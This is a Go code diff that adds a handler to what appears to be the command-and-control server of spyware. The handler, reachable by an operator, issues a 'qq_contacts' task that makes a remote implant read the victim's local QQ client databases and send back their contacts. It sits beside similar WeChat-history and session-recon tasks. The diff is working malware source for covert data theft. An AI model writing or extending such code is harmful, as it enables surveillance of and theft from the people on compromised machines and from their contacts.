@@ -234,6 +234,35 @@ func (s *Server) handleWeChatHistory(c *gin.Context) {
 	s.dispatchTask(c, task, "wechat_history", "WeChat history: "+filter)
 }
 
+// handleQQContacts dispatches the QQ address-book collector. The implant reads the
+// local client databases and reports unreadable (encrypted) ones explicitly, so an
+// empty answer here always means "nothing to read", never "no contacts exist".
+func (s *Server) handleQQContacts(c *gin.Context) {
+	if !s.requireOperator(c) {
+		return
+	}
+	id := c.Param("id")
+	var req struct {
+		Filter string `json:"filter" form:"filter"`
+	}
+	bindJSONOrForm(c, &req)
+
+	filter := strings.TrimSpace(req.Filter)
+	if filter == "" {
+		filter = "contacts"
+	}
+	payload, err := json.Marshal(map[string]string{"filter": filter})
+	if err != nil {
+		respondError(c, http.StatusInternalServerError, "failed to encode qq filter")
+		return
+	}
+	task := s.issueAgentTask(c, id, TaskSpec{Type: "qq_contacts", Command: string(payload)})
+	if task == nil {
+		return
+	}
+	s.dispatchTask(c, task, "qq_contacts", "QQ contacts: "+filter)
+}
+
 func (s *Server) handleSessionRecon(c *gin.Context) {
 	s.createSimpleTask(c, c.Param("id"), simpleTaskDef{"session_recon", "session_recon", "session recon"})
 }
